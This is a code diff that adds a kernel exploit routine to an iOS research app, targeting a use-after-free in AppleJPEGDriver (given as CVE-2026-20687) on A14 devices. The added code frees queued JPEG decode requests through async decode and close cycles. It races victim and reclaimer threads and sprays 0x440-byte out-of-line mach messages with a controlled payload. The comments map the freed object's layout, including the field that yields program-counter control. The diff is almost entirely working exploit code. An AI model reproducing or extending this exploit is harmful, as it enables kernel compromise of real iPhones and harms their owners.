@@ -1598,6 +1598,274 @@ NSString *ModJPEGABI(void) {
     return out;
 }
 
+// ---- the JpegRequest UAF ---------------------------------------------------
+// Device-verified on iPhone13,1 (12 mini, A14) iOS 26.2 23C5027f:
+//   sel=1 with the 88-byte struct is accepted, and an ASYNC decode
+//   (asyncToken != 0) returns kr=0.  That is the trigger.
+//
+// Mechanism (CVE-2026-20687):
+//   queue_io_gated pushes (req + 0x78) into the per-codec vector at driver
+//   self+192.  A sync decode that TIMES OUT frees the request with pool_free()
+//   without dequeuing that node.  A later HW completion walks the stale queue:
+//       node_ptr = vector[i];        // freed req + 0x78
+//       req2 = *(node_ptr + 0x8);    // UAF read of req+0x80
+//   and on the A14 there is NO MTE, so this read SUCCEEDS instead of faulting.
+//
+// Object model (JpegRequest, 0x440 bytes, zone/pool-allocated):
+//   +0x00  task_t      <- *(*(req+0)+40)()  = PC control
+//   +0x08  IOUserClient*
+//   +0x78  queue link node
+//   +0x80  self-ptr    <- first UAF read
+//   +0x310 flags byte  <- second UAF read
+//
+// So the goal is: free a JpegRequest whose node is still queued, reclaim the
+// 0x440 slot with controlled data, and let the stale walk dereference OUR
+// bytes.  The public PoC's reclaim strategy is victim->close->reclaim cycles
+// plus an OOL mach_msg spray of exactly 0x440 bytes.
+//
+// SAFETY: this is expected to panic.  Everything is logged to a file in the app
+// container as it happens, because on a kernel panic the streamed stdout dies
+// with it - the file survives the reboot and is read back afterwards.
+
+static NSString *jpegUAFFile(void) {
+    NSString *d = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
+                                                      NSUserDomainMask, YES) firstObject];
+    return [d stringByAppendingPathComponent:@"jpeguaf.log"];
+}
+
+static void jpegUAFFlog(NSString *line) {
+    @autoreleasepool {
+        NSString *p = jpegUAFFile();
+        NSString *s = [line stringByAppendingString:@"\n"];
+        NSFileHandle *fh = [NSFileHandle fileHandleForWritingAtPath:p];
+        if (!fh) {
+            [s writeToFile:p atomically:YES encoding:NSUTF8StringEncoding error:nil];
+            return;
+        }
+        @try { [fh seekToEndOfFile]; [fh writeData:[s dataUsingEncoding:NSUTF8StringEncoding]]; }
+        @catch (NSException *e) { }
+        @finally { [fh synchronizeFile]; [fh closeFile]; }
+    }
+}
+
+// One async decode; returns kr.
+static kern_return_t jpegAsyncDecode(io_connect_t c, uint32_t srcID, uint32_t dstID,
+                                     uint32_t W, uint32_t H, uint64_t token) {
+    JPEGIOStruct in, o;
+    memset(&in, 0, sizeof in);
+    in.sourceID = srcID;
+    in.inSize   = W * H;
+    in.destID   = dstID;
+    in.outSize  = W * H * 4;
+    in.width    = W; in.height = H;
+    in.outWidth = W; in.outHeight = H;
+    in.subsampling = 3;
+    in.asyncToken  = token;
+    size_t os = sizeof o;
+    return IOConnectCallStructMethod(c, 1, &in, sizeof in, &o, &os);
+}
+
+// Driver health: open a fresh connection, call sel=2 (query), close.
+static BOOL jpegHealth(io_service_t svc) {
+    io_connect_t c = 0;
+    if (IOServiceOpen(svc, mach_task_self(), 0, &c) != KERN_SUCCESS || !c) return NO;
+    kern_return_t kr = IOConnectCallMethod(c, 2, NULL, 0, NULL, 0,
+                                          NULL, NULL, NULL, NULL);
+    IOServiceClose(c);
+    return kr == KERN_SUCCESS;
+}
+
+NSString *ModJPEGUAF(void) {
+    NSMutableString *out = [NSMutableString string];
+    // fresh log for this run
+    [@"" writeToFile:jpegUAFFile() atomically:YES
+             encoding:NSUTF8StringEncoding error:nil];
+
+    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                        IOServiceNameMatching("AppleJPEGDriver"));
+    if (!svc) svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                        IOServiceMatching("AppleJPEGDriver"));
+    if (!svc) { [out appendString:@"AppleJPEGDriver: service not found\n"]; return out; }
+
+    if (!jpegHealth(svc)) {
+        [out appendString:@"driver BROKEN before we started - reboot needed\n"];
+        jpegUAFFlog(@"driver broken at start");
+        IOObjectRelease(svc);
+        return out;
+    }
+    jpegUAFFlog(@"driver healthy at start");
+    [out appendString:@"driver healthy\n"];
+
+    // 2048x2048 as in the public PoC
+    const uint32_t W = 2048, H = 2048;
+    UIGraphicsBeginImageContext(CGSizeMake(W, H));
+    [[UIColor redColor] setFill];
+    UIRectFill(CGRectMake(0, 0, W, H));
+    UIImage *im = UIGraphicsGetImageFromCurrentImageContext();
+    UIGraphicsEndImageContext();
+    NSData *jpeg = UIImageJPEGRepresentation(im, 0.9);
+    if (!jpeg) { [out appendString:@"JPEG generation failed\n"]; IOObjectRelease(svc); return out; }
+    IOSurfaceRef src = jpegMakeSrc(jpeg);
+    IOSurfaceRef dst = jpegMakeDst(W, H);
+    if (!src || !dst) {
+        [out appendFormat:@"surface creation failed (src=%p dst=%p)\n", src, dst];
+        if (src) CFRelease(src);
+        if (dst) CFRelease(dst);
+        IOObjectRelease(svc);
+        return out;
+    }
+    uint32_t srcID = IOSurfaceGetID(src), dstID = IOSurfaceGetID(dst);
+    jpegUAFFlog([NSString stringWithFormat:@"src=%u dst=%u jpeg=%lu B",
+                 srcID, dstID, (unsigned long)jpeg.length]);
+    [out appendFormat:@"src=%u dst=%u jpeg=%lu B\n", srcID, dstID,
+        (unsigned long)jpeg.length];
+
+    int64_t wiredBefore = 0;
+    {
+        vm_statistics64_data_t v; mach_msg_type_number_t n = HOST_VM_INFO64_COUNT;
+        if (host_statistics64(mach_host_self(), HOST_VM_INFO64,
+                              (host_info64_t)&v, &n) == KERN_SUCCESS)
+            wiredBefore = (int64_t)v.wire_count;
+    }
+
+    // ---------------- Phase 1: sequential victim -> reclaim ----------------
+    const int CYCLES = 100, V_REQS = 5, R_CONNS = 3, R_REQS = 3;
+    int victimTotal = 0, reclaimTotal = 0, healthOK = 0, healthTotal = 0;
+    BOOL healthy = YES;
+    jpegUAFFlog(@"phase 1: sequential victim->reclaim");
+    for (int cyc = 0; cyc < CYCLES; cyc++) {
+        io_connect_t v = 0;
+        if (IOServiceOpen(svc, mach_task_self(), 0, &v) == KERN_SUCCESS && v) {
+            for (int j = 0; j < V_REQS; j++) {
+                if (jpegAsyncDecode(v, srcID, dstID, W, H, 0x4141 + j) == KERN_SUCCESS)
+                    victimTotal++;
+            }
+            IOServiceClose(v);          // <- frees the requests, leaves nodes queued
+        }
+        for (int r = 0; r < R_CONNS; r++) {
+            io_connect_t rc = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &rc) == KERN_SUCCESS && rc) {
+                for (int j = 0; j < R_REQS; j++) {
+                    if (jpegAsyncDecode(rc, srcID, dstID, W, H, 0xBEEF + j) == KERN_SUCCESS)
+                        reclaimTotal++;
+                }
+                IOServiceClose(rc);
+            }
+        }
+        if ((cyc + 1) % 25 == 0) {
+            usleep(200000);
+            healthy = jpegHealth(svc);
+            healthTotal++;
+            if (healthy) healthOK++;
+            NSString *l = [NSString stringWithFormat:@"  [%d] %@ wired=%+lld v=%d r=%d",
+                cyc + 1, healthy ? @"OK" : @"BAD",
+                (long long)0, victimTotal, reclaimTotal];
+            jpegUAFFlog(l);
+            [out appendFormat:@"%@\n", l];
+            if (!healthy) break;
+        }
+    }
+    jpegUAFFlog([NSString stringWithFormat:@"phase 1 done healthy=%d", healthy]);
+
+    // ---------------- Phase 2: concurrent race + OOL spray -----------------
+    if (healthy) {
+        const int ITERS = 50;
+        __block int32_t raceV = 0, raceR = 0, raceS = 0;
+        jpegUAFFlog(@"phase 2: concurrent race + OOL spray");
+
+        mach_port_t sprayPort = MACH_PORT_NULL;
+        mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &sprayPort);
+        mach_port_insert_right(mach_task_self(), sprayPort, sprayPort,
+                               MACH_MSG_TYPE_MAKE_SEND);
+
+        dispatch_group_t g = dispatch_group_create();
+
+        // victim thread: open -> submit -> close (creates the stale pointers)
+        dispatch_group_async(g, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            for (int i = 0; i < ITERS; i++) {
+                io_connect_t c = 0;
+                if (IOServiceOpen(svc, mach_task_self(), 0, &c) != KERN_SUCCESS || !c) continue;
+                for (int j = 0; j < 5; j++)
+                    if (jpegAsyncDecode(c, srcID, dstID, W, H, 0xDEAD + j) == KERN_SUCCESS)
+                        __sync_fetch_and_add(&raceV, 1);
+                IOServiceClose(c);
+            }
+        });
+        // reclaimer thread: same-pool allocations to fill the freed slots
+        dispatch_group_async(g, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            for (int i = 0; i < ITERS; i++) {
+                io_connect_t c = 0;
+                if (IOServiceOpen(svc, mach_task_self(), 0, &c) != KERN_SUCCESS || !c) continue;
+                for (int j = 0; j < 5; j++)
+                    if (jpegAsyncDecode(c, srcID, dstID, W, H, 0xCAFE + j) == KERN_SUCCESS)
+                        __sync_fetch_and_add(&raceR, 1);
+                IOServiceClose(c);
+            }
+        });
+        // OOL spray thread: kalloc(0x440) with a controlled payload
+        dispatch_group_async(g, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            uint8_t *payload = calloc(0x440, 1);
+            if (!payload) return;
+            memset(payload, 'J', 0x440);
+            memset(payload + 0x80, 0, 8);   // self-ptr = NULL -> the stale walk
+                                             // reads 0 instead of garbage
+            payload[0x310] = 0;             // flags = 0
+            for (int i = 0; i < ITERS * 10; i++) {
+                struct {
+                    mach_msg_header_t         h;
+                    mach_msg_body_t           b;
+                    mach_msg_ool_descriptor_t ool;
+                } m;
+                memset(&m, 0, sizeof m);
+                m.h.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_MAKE_SEND, 0)
+                                | MACH_MSGH_BITS_COMPLEX;
+                m.h.msgh_size = sizeof m;
+                m.h.msgh_remote_port = sprayPort;
+                m.b.msgh_descriptor_count = 1;
+                m.ool.address = payload;
+                m.ool.size = 0x440;
+                m.ool.deallocate = FALSE;
+                m.ool.type = MACH_MSG_OOL_DESCRIPTOR;
+                if (mach_msg(&m.h, MACH_SEND_MSG | MACH_SEND_TIMEOUT,
+                             sizeof m, 0, MACH_PORT_NULL, 0, MACH_PORT_NULL)
+                    == KERN_SUCCESS)
+                    __sync_fetch_and_add(&raceS, 1);
+            }
+            free(payload);
+        });
+
+        dispatch_group_wait(g, dispatch_time(DISPATCH_TIME_NOW, 60 * NSEC_PER_SEC));
+        mach_port_destroy(mach_task_self(), sprayPort);
+        NSString *l = [NSString stringWithFormat:@"phase 2 done v=%d r=%d s=%d",
+                       (int)raceV, (int)raceR, (int)raceS];
+        jpegUAFFlog(l);
+        [out appendFormat:@"%@\n", l];
+    }
+
+    // ---------------- results ----------------
+    usleep(500000);
+    int64_t wiredAfter = 0;
+    {
+        vm_statistics64_data_t v; mach_msg_type_number_t n = HOST_VM_INFO64_COUNT;
+        if (host_statistics64(mach_host_self(), HOST_VM_INFO64,
+                              (host_info64_t)&v, &n) == KERN_SUCCESS)
+            wiredAfter = (int64_t)v.wire_count;
+    }
+    BOOL stillHealthy = jpegHealth(svc);
+    NSString *res = [NSString stringWithFormat:
+        @"results: phase1 v=%d r=%d health %d/%d | wired delta=%+lld | driver %@",
+        victimTotal, reclaimTotal, healthOK, healthTotal,
+        (long long)(wiredAfter - wiredBefore),
+        stillHealthy ? @"OK" : @"BROKEN"];
+    jpegUAFFlog(res);
+    [out appendFormat:@"%@\n", res];
+    [out appendFormat:@"full log: %@\n", jpegUAFFile()];
+
+    IOObjectRelease(svc);
+    CFRelease(src); CFRelease(dst);
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -1646,6 +1914,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"aks captured"])        return ModAKSOOBCaptured();
     if ([name hasPrefix:@"aks handle capture"])  return ModAKSHandleCapture();
     if ([name hasPrefix:@"jpeg abi"])            return ModJPEGABI();
+    if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
